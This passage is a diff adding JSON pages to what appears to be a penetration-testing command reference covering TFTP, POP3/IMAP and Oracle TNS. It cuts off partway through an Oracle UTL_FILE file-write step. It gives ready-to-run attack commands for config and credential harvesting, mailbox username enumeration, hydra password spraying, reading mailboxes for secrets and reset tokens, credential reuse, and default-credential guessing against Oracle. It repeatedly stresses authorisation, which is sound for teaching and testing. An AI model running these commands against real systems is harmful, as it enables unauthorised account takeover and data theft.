@@ -11124,6 +11124,1229 @@
    "commandCount": 6
   },
   {
+   "slug": "tftp",
+   "title": "TFTP — Complete Command Reference",
+   "navTitle": "",
+   "icon": "📦",
+   "sector": "network",
+   "group": "network",
+   "groupLabel": "Network Services",
+   "kind": "service",
+   "order": 130,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "tftp"
+   ],
+   "description": "TFTP is FTP with the safety rails removed: UDP 69, no authentication, no directory listing, and often a writable directory. When it is open you can usually read a device config or boot image by guessing the filename, and sometimes upload a replacement. There is nothing to log in to — the whole protocol is the misconfiguration.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "tftp-detect-tftp",
+     "title": "Detect TFTP",
+     "rawTitle": "Detect TFTP",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "tftp-01",
+       "n": "01",
+       "title": "Probe UDP 69",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo nmap -sU -p69 -sV <TARGET_IP>\nsudo nmap -sU -p69 --script tftp-enum <TARGET_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`69/udp open` and filenames returned by `tftp-enum`.",
+        "decision": "open and a filename returns → Step 02. `open|filtered` with no data → send a real read in Step 02; a UDP scan alone is not proof.",
+        "next": "Step 02.",
+        "mistake": "scanning UDP through a SOCKS proxy. SOCKS carries TCP only; run the probe from the pivot.",
+        "evidence": "the nmap UDP result and the filename list."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "tftp",
+       "tags": [
+        "tftp"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tftp-02",
+       "n": "02",
+       "title": "Read a file you can name",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "tftp <TARGET_IP> -c get config.txt\ntftp <TARGET_IP> -c get running-config\ntftp -m binary <TARGET_IP> -c get firmware.bin\nls -l config.txt running-config firmware.bin"
+        },
+        {
+         "lang": "text",
+         "code": "tftp <TARGET_IP>\nbinary\nget config.txt\nget running-config\nquit"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a file that arrives locally and is non-empty, especially a device configuration or backup.",
+        "decision": "`running-config` or `config.txt` arrives → Step 03. `File not found` → the filename is wrong; go to Step 03 and enumerate.",
+        "next": "Step 03.",
+        "mistake": "leaving the client in ASCII mode for a binary image. Run `binary` (or `-m binary`) or the download is corrupted.",
+        "evidence": "the exact filename, the byte size, and a hash of the file."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "tftp",
+       "tags": [
+        "tftp"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "tftp-anonymous-access",
+     "title": "Anonymous access",
+     "rawTitle": "Anonymous access",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "tftp-03",
+       "n": "03",
+       "title": "Enumerate filenames",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nmap -sU -p69 --script tftp-enum --script-args tftp-enum.filelist=<WORDLIST> <TARGET_IP>\ntftp <TARGET_IP> -c get <FILE>\ntftp <TARGET_IP> -c get backup.cfg\ntftp <TARGET_IP> -c get startup-config"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "any filename the server accepts. TFTP has no listing, so every hit is a guess that landed.",
+        "decision": "a config or backup returns → Step 04. Nothing returns → the directory may be write-only or the service is a honeypot; test Step 05 carefully.",
+        "next": "Step 04.",
+        "mistake": "assuming a failed `get` means the service is closed. TFTP returns an error packet per filename; only the UDP port state tells you it is listening.",
+        "evidence": "the wordlist used and every filename that returned data."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "tftp",
+       "tags": [
+        "tftp"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tftp-04",
+       "n": "04",
+       "title": "Harvest the file",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "strings config.txt | grep -iE \"pass|secret|community|key|user\"\ngrep -iE \"enable|username|password|snmp-server\" running-config\nfile firmware.bin\nbinwalk firmware.bin"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "an enable password, SNMP community, VPN key, or a firmware image with embedded credentials.",
+        "decision": "a credential appears → validate it on SSH, SMB, or the device's management interface. No credential but firmware → extract it offline.",
+        "next": "the relevant service page or credential reuse.",
+        "mistake": "reading only the first screen of a long config. Pipe it through a search and keep the whole file as evidence.",
+        "evidence": "the filename, the matching line, and the credential (redacted in a shared report)."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "tftp",
+       "tags": [
+        "tftp"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "tftp-exploit",
+     "title": "Exploit",
+     "rawTitle": "Exploit",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "tftp-05",
+       "n": "05",
+       "title": "Test unauthenticated write",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "echo test > shell.txt\ntftp <TARGET_IP> -c put shell.txt\ntftp <TARGET_IP> -c get shell.txt"
+        },
+        {
+         "lang": "text",
+         "code": "tftp <TARGET_IP>\nbinary\nput shell.txt\nget shell.txt\nquit"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a successful `put`, then the same bytes on `get`.",
+        "decision": "write works → record it as an impact finding. On a network device, a writable config path can change the running configuration; get explicit authorisation before touching it.",
+        "next": "evidence capture.",
+        "mistake": "overwriting a live device config as a \"test\". Upload a harmless canary filename and remove it afterwards.",
+        "evidence": "the upload command, the read-back, and the cleanup."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "tftp",
+       "tags": [
+        "tftp"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "tftp-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "69/udp open",
+         "Try a known filename (Step 02)",
+         "Expect a directory listing"
+        ],
+        [
+         "Filename returns data",
+         "Read the config (Step 04)",
+         "Stop at the first file"
+        ],
+        [
+         "`File not found`",
+         "Enumerate names (Step 03)",
+         "Conclude the service is closed"
+        ],
+        [
+         "Write succeeds",
+         "Record impact (Step 05)",
+         "Change a live config without approval"
+        ],
+        [
+         "Credential in a config",
+         "Reuse it (Step 04)",
+         "Leave it unrecorded"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "tftp-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`Timeout` on every get",
+         "Wrong filename or filtered UDP",
+         "Confirm the port from the pivot"
+        ],
+        [
+         "Download corrupt",
+         "ASCII mode for a binary",
+         "`binary` / `-m binary`"
+        ],
+        [
+         "`Permission denied` on put",
+         "Directory is read-only",
+         "Record read access and move on"
+        ],
+        [
+         "Works locally, not through a pivot",
+         "SOCKS has no UDP",
+         "Run TFTP from the pivot"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "tftp-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The UDP port state and the filename list.",
+        "Every file retrieved, with size and hash.",
+        "The exact line containing a credential or config weakness.",
+        "For write access: the canary name, the read-back, and the cleanup."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "tftp-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`man tftp`, `nmap --script-help tftp-enum`.",
+        "RFC 1350, the TFTP protocol:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "tftp-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `tftp` client and `nmap` script list. No TFTP server was contacted, so every step is **Documented**. Write access and credential reuse are environment dependent and must be authorised before testing."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 5,
+   "commandCount": 7
+  },
+  {
+   "slug": "pop3-imap",
+   "title": "POP3 & IMAP — Complete Command Reference",
+   "navTitle": "",
+   "icon": "📬",
+   "sector": "network",
+   "group": "network",
+   "groupLabel": "Network Services",
+   "kind": "service",
+   "order": 140,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "pop3",
+    "imap"
+   ],
+   "description": "POP3 and IMAP are the read side of the mail server. When SMTP gives you a username list, these two services turn it into mailbox access — and a mailbox is where password resets, invoices, VPN configs and internal credentials actually live. POP3 is a simple mailbox with a `USER` oracle; IMAP is a tagged command protocol with folders and server-side search. One page, because you meet them together on 110/143 and their TLS ports 995/993.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "pop3-imap-detect-pop3-and-imap",
+     "title": "Detect POP3 and IMAP",
+     "rawTitle": "Detect POP3 and IMAP",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "pop3-imap-01",
+       "n": "01",
+       "title": "Fingerprint the mail stores",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nmap -sV -p110,143,993,995 <TARGET_IP>\nnmap -p110 --script pop3-capabilities <TARGET_IP>\nnmap -p143 --script imap-capabilities <TARGET_IP>\nnc -nv <TARGET_IP> 110\nnc -nv <TARGET_IP> 143"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`+OK` on 110 and `* OK` on 143, plus the `CAPA`/`CAPABILITY` feature list.",
+        "decision": "plaintext ports open → Step 02. Only 993/995 → use the TLS forms in Step 07.",
+        "next": "Step 02.",
+        "mistake": "treating a TLS-only server as closed because 110/143 refuse. Try 995/993 with `openssl s_client`.",
+        "evidence": "the banner, version, and capability list for each port."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "imap",
+       "tags": [
+        "imap"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "pop3-imap-anonymous-access",
+     "title": "Anonymous access",
+     "rawTitle": "Anonymous access",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "pop3-imap-02",
+       "n": "02",
+       "title": "Test the POP3 user oracle",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "telnet <TARGET_IP> 110"
+        },
+        {
+         "lang": "text",
+         "code": "CAPA\nUSER <USERNAME>\nUSER this-user-cannot-exist\nQUIT"
+        },
+        {
+         "lang": "bash",
+         "code": "for u in $(cat <USERLIST>); do printf 'USER %s\\r\\nQUIT\\r\\n' \"$u\" | nc -w 3 <TARGET_IP> 110 | sed -n '2p' | grep -q '^+OK' && echo \"[+] valid: $u\"; done"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`+OK` for an existing mailbox and `-ERR` for a missing one, and whether `CAPA` advertises `USER`.",
+        "decision": "a reliable oracle → Step 06 (spray). Every name returns `+OK` → the server hides the answer; move to Step 03 with known accounts.",
+        "next": "Step 03 or Step 06.",
+        "mistake": "sending `PASS` before the `USER` reply. POP3 is line-synchronised; wait for `+OK` first.",
+        "evidence": "the response for one known-good and one known-bad mailbox."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "pop3",
+       "tags": [
+        "pop3"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "pop3-imap-03",
+       "n": "03",
+       "title": "Read a POP3 mailbox",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "telnet <TARGET_IP> 110"
+        },
+        {
+         "lang": "text",
+         "code": "USER <USERNAME>\nPASS <PASSWORD>\nSTAT\nLIST\nUIDL\nRETR 1\nTOP 1 10\nQUIT"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a message count from `STAT`, message sizes from `LIST`, and content from `RETR`.",
+        "decision": "login works → read the mailbox and go to Step 08. `-ERR authentication failed` → the credential is wrong; try Step 06.",
+        "next": "Step 08.",
+        "mistake": "using `DELE` while triaging. It marks messages for deletion and `QUIT` commits it; use `RSET` if you did.",
+        "evidence": "`STAT` output, the message list, and the extracted content."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "pop3",
+       "tags": [
+        "pop3"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "pop3-imap-04",
+       "n": "04",
+       "title": "Read an IMAP mailbox",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "telnet <TARGET_IP> 143"
+        },
+        {
+         "lang": "text",
+         "code": "a0 CAPABILITY\na1 LOGIN <USERNAME> <PASSWORD>\na2 LIST \"\" \"*\"\na3 EXAMINE INBOX\na4 FETCH 1 BODY.PEEK[]\na5 FETCH 1 BODY[HEADER.FIELDS (SUBJECT FROM DATE)]\na6 LOGOUT"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`a1 OK` on login, the folder list from `LIST`, and message content from `FETCH`.",
+        "decision": "login works → Step 05. `a1 NO` → wrong credential, or the account needs a domain suffix; try Step 06.",
+        "next": "Step 05.",
+        "mistake": "forgetting the command tag. IMAP requires a unique tag on every line; without it the server answers `BAD`.",
+        "evidence": "the capability list, folder list, and fetched headers."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "imap",
+       "tags": [
+        "imap"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "pop3-imap-05",
+       "n": "05",
+       "title": "Search the mailbox server-side",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "a0 SELECT INBOX\na1 SEARCH SUBJECT \"password\"\na2 SEARCH FROM \"admin\"\na3 SEARCH CHARSET UTF-8 TEXT \"invoice\"\na4 FETCH 2 BODY[TEXT]\na5 FETCH 2 BODY[HEADER.FIELDS (SUBJECT FROM DATE)]\na6 LOGOUT"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "password-reset mails, admin messages, invoices with account details, and attachments named like configs.",
+        "decision": "a credential appears → Step 08. Nothing useful → keep the mailbox as evidence and move on; do not delete mail.",
+        "next": "Step 08.",
+        "mistake": "using `EXAMINE` and then trying to `STORE` flags. `EXAMINE` is read-only; `SELECT` is the read-write form.",
+        "evidence": "the search query and the matching message headers."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "imap",
+       "tags": [
+        "imap"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "pop3-imap-exploit",
+     "title": "Exploit",
+     "rawTitle": "Exploit",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "pop3-imap-06",
+       "n": "06",
+       "title": "Spray the mail accounts",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "hydra -L <USERLIST> -p 'Company01!' -f <TARGET_IP> pop3\nhydra -l <USERNAME> -P <WORDLIST> <TARGET_IP> pop3\nhydra -L <USERLIST> -P <WORDLIST> -t 4 <TARGET_IP> imap\nhydra -L <USERLIST> -p 'Company01!' -f -s 995 -S <TARGET_IP> pop3\nhydra -L <USERLIST> -p 'Company01!' -f -s 993 -S <TARGET_IP> imap"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "read the domain password policy first (Passwords page). Use low thread counts; mail servers often lock accounts after a handful of failures.",
+        "lookFor": "one valid pair and the difference between a bad password and a locked account.",
+        "decision": "a hit → Step 03 or Step 04. Lockout threshold is low → stop after one attempt per account.",
+        "next": "the matching read step.",
+        "mistake": "running the full matrix at default threads. POP3/IMAP lockouts are quiet and fast.",
+        "evidence": "the policy respected, the attempt count, and the valid pair."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "imap",
+       "tags": [
+        "imap"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "pop3-imap-07",
+       "n": "07",
+       "title": "Use TLS when the cleartext port is filtered",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "openssl s_client -connect <TARGET_IP>:995 -quiet\nopenssl s_client -starttls pop3 -connect <TARGET_IP>:110\nopenssl s_client -connect <TARGET_IP>:993 -quiet\nopenssl s_client -starttls imap -connect <TARGET_IP>:143\ncurl \"pop3://<USERNAME>:<PASSWORD>@<TARGET_IP>/1\"\ncurl --ssl-reqd \"pop3://<USERNAME>:<PASSWORD>@<TARGET_IP>/1\"\ncurl -k \"imaps://<TARGET_IP>/INBOX\" --user \"<USERNAME>:<PASSWORD>\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a completed TLS handshake and the protocol banner inside the tunnel.",
+        "decision": "handshake works → run the read steps inside `openssl s_client`, or use the `curl` forms. Certificate error → `-k` for a lab self-signed cert; record the exception.",
+        "next": "Step 03 or Step 04.",
+        "mistake": "pointing `curl pop3://` at port 995. The scheme and the port must agree; use `pop3s://` for implicit TLS.",
+        "evidence": "the TLS version, certificate subject, and successful login."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "imap",
+       "tags": [
+        "imap"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "pop3-imap-08",
+       "n": "08",
+       "title": "Turn mail into access",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "grep -RIniE \"password|passwd|vpn|ssh|api[_-]?key|token\" mailbox/\ngrep -RIniE \"BEGIN (RSA|OPENSSH) PRIVATE KEY\" mailbox/\nnxc smb <TARGET_IP> -u <USERNAME> -p '<PASSWORD>'\nssh <USERNAME>@<TARGET_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a plaintext credential, a private key, a VPN profile, or a password-reset link with a token.",
+        "decision": "a credential works elsewhere → move to that service. A reset token is live → use it before it expires. Nothing works → the mailbox is still evidence of access.",
+        "next": "the service the credential opened.",
+        "mistake": "reporting mailbox access without proving it. Include the message header and the account you read.",
+        "evidence": "the message source, the credential (redacted), and the service it opened."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "pop3",
+       "tags": [
+        "pop3"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "pop3-imap-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "110/143 open",
+         "Grab the banner (Step 01)",
+         "Assume anonymous mail access"
+        ],
+        [
+         "`USER` answers",
+         "Enumerate mailboxes (Step 02)",
+         "Trust a catch-all reply"
+        ],
+        [
+         "POP3 login works",
+         "Read with `RETR` (Step 03)",
+         "Delete messages"
+        ],
+        [
+         "IMAP login works",
+         "Search server-side (Steps 04-05)",
+         "Fetch every message blindly"
+        ],
+        [
+         "Only 993/995 open",
+         "TLS forms (Step 07)",
+         "Treat the service as closed"
+        ],
+        [
+         "Credential in mail",
+         "Reuse it (Step 08)",
+         "Stop at \"I read the mailbox\""
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "pop3-imap-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`-ERR [AUTH] Authentication failed`",
+         "Wrong password or auth disabled",
+         "Try the full address as the username"
+        ],
+        [
+         "IMAP `BAD` on every command",
+         "Missing or reused tag",
+         "Give each command a unique tag"
+        ],
+        [
+         "`USER` always `+OK`",
+         "Enumeration protection",
+         "Use known accounts from SMTP/LDAP"
+        ],
+        [
+         "TLS handshake fails",
+         "Old cipher or wrong port",
+         "Try `-starttls` vs implicit TLS"
+        ],
+        [
+         "Hydra locks accounts",
+         "Too many threads",
+         "`-t 1`, one password per account"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "pop3-imap-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The banner and capability list for POP3 and IMAP.",
+        "The mailbox-enumeration result and the catch-all check.",
+        "The account that authenticated and the protocol/port.",
+        "The message headers and the credential or token found.",
+        "The service the recovered credential opened."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "pop3-imap-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`man curl`, `man hydra`, `openssl s_client -help`.",
+        "RFC 1939 (POP3):",
+        "RFC 3501 (IMAP4rev1):"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "pop3-imap-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the local `curl`, `hydra`, `openssl` and `telnet` behaviour. No mail store was contacted, so every step is **Documented**. Mailbox enumeration and lockout behaviour are server specific; TLS steps depend on the certificate and cipher policy."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 8,
+   "commandCount": 12
+  },
+  {
+   "slug": "oracle-tns",
+   "title": "Oracle TNS — Complete Command Reference",
+   "navTitle": "",
+   "icon": "🅾️",
+   "sector": "network",
+   "group": "network",
+   "groupLabel": "Network Services",
+   "kind": "service",
+   "order": 150,
+   "reviewed": "2026-12-05",
+   "tags": [
+    "oracle"
+   ],
+   "description": "Oracle TNS is a listener on 1521 that answers with a database SID before anyone authenticates. Default accounts (`scott/tiger`, `system/manager`) are still common in labs, and a `sysdba` login can read files or drop a webshell through `UTL_FILE`. The path is: fingerprint the listener, guess the SID, guess the credential, then use the database as a file-write primitive.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "oracle-tns-detect-oracle-tns",
+     "title": "Detect Oracle TNS",
+     "rawTitle": "Detect Oracle TNS",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "oracle-tns-01",
+       "n": "01",
+       "title": "Fingerprint the listener",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo nmap -p1521 -sV --open <TARGET_IP>\nnmap -p1521 --script oracle-sid-brute <TARGET_IP>\nnmap -p1521 --script oracle-tns-version <TARGET_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`1521/tcp open`, a TNS version banner, and any SID returned by the script.",
+        "decision": "a SID appears → Step 03. No SID but the port answers → Step 02.",
+        "next": "Step 02 or Step 03.",
+        "mistake": "treating a closed 1521 as \"no Oracle\". The listener can run on 1522, 1526, or a custom port; check all open high ports.",
+        "evidence": "the listener banner and any SID the script returns."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "oracle",
+       "tags": [
+        "oracle"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "oracle-tns-enumerate",
+     "title": "Enumerate",
+     "rawTitle": "Enumerate",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "oracle-tns-02",
+       "n": "02",
+       "title": "Guess SIDs with ODAT",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "./odat.py sidguesser -s <TARGET_IP>\n./odat.py sidguesser -s <TARGET_IP> -p 1521"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "ODAT (`odat.py`) is not installed on the audit host. Clone it from its project page and run it with `python3`; a valid SID is required before credentials can be tested.",
+        "lookFor": "`Valid SID found` and the SID name (often `XE`, `ORCL`, or `XEPDB1`).",
+        "decision": "a SID returns → Step 03. Nothing returns → the listener may reject the probe, or a firewall allows only the real client; try from the pivot.",
+        "next": "Step 03.",
+        "mistake": "spraying credentials before you have a SID. Every login needs `user/pass@host:port/SID`.",
+        "evidence": "the SID and the listener response."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "oracle",
+       "tags": [
+        "oracle"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "oracle-tns-anonymous-access",
+     "title": "Anonymous access",
+     "rawTitle": "Anonymous access",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "oracle-tns-03",
+       "n": "03",
+       "title": "Test default credentials",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sqlplus scott/tiger@<TARGET_IP>:1521/<DATABASE>\nsqlplus system/manager@<TARGET_IP>:1521/<DATABASE>\nsqlplus <USERNAME>/<PASSWORD>@<TARGET_IP>:1521/<DATABASE> as sysdba\n./odat.py passwordguesser -s <TARGET_IP> -d <DATABASE>\n./odat.py passwordguesser -s <TARGET_IP> -d <DATABASE> --accounts-file accounts.txt"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "`sqlplus` (Oracle Instant Client) is not installed on the audit host. ODAT can test the same accounts without it.",
+        "lookFor": "a SQL prompt, `ORA-01017` (invalid credential), or `ORA-01031` (insufficient privileges).",
+        "decision": "login works → Step 04. `ORA-01017` for every default → the SID is right but the password is not; keep the SID and move on.",
+        "next": "Step 04.",
+        "mistake": "reading `ORA-01031` as a bad password. It means the account authenticated but lacks the privilege you asked for.",
+        "evidence": "the SID, the account, and the exact Oracle error code."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "oracle",
+       "tags": [
+        "oracle"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "oracle-tns-04",
+       "n": "04",
+       "title": "Enumerate the database",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "select * from v$version;\nselect name from v$database;\nselect username from dba_users;\nselect * from dba_role_privs where grantee = 'SCOTT';\nselect * from dba_sys_privs where grantee = 'SCOTT';\nselect * from dba_tables;"
+        },
+        {
+         "lang": "bash",
+         "code": "./odat.py sql -s <TARGET_IP> -d <DATABASE> -U <USERNAME> -P '<PASSWORD>' -s \"select username from dba_users\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "a working Oracle account and a SQL client (`sqlplus` or ODAT's `sql` module).",
+        "lookFor": "the database version, other accounts, `DBA` or `SYSDBA` grants, and application tables.",
+        "decision": "`SYSDBA` or `DBA` → Step 05. A normal account → dump its tables and look for credentials, then reuse them.",
+        "next": "Step 05 or credential reuse.",
+        "mistake": "stopping at the login. The privilege query decides whether file upload is possible.",
+        "evidence": "the version, user list, and role grants."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "oracle",
+       "tags": [
+        "oracle"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "oracle-tns-exploit",
+     "title": "Exploit",
+     "rawTitle": "Exploit",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "oracle-tns-05",
+       "n": "05",
+       "title": "Run the ODAT audit",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "./odat.py all -s <TARGET_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "a reachable listener and ODAT. `all` performs several intrusive checks; confirm scope first.",
+        "lookFor": "a summary of valid SIDs, working credentials, and any module that reached code execution or file access.",
+        "decision": "a working pair and a privileged account → Step 06. Only a low-privilege account → go back to Step 04 and dump data.",
+        "next": "Step 06.",
+        "mistake": "running `all` against a production listener. It is noisy and can trip monitoring; use the targeted modules on a real engagement.",
+        "evidence": "the ODAT output, especially the credential and privilege it found."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "oracle",
+       "tags": [
+        "oracle"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "oracle-tns-06",
+       "n": "06",
+       "title": "Write a file through UTL_FILE",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
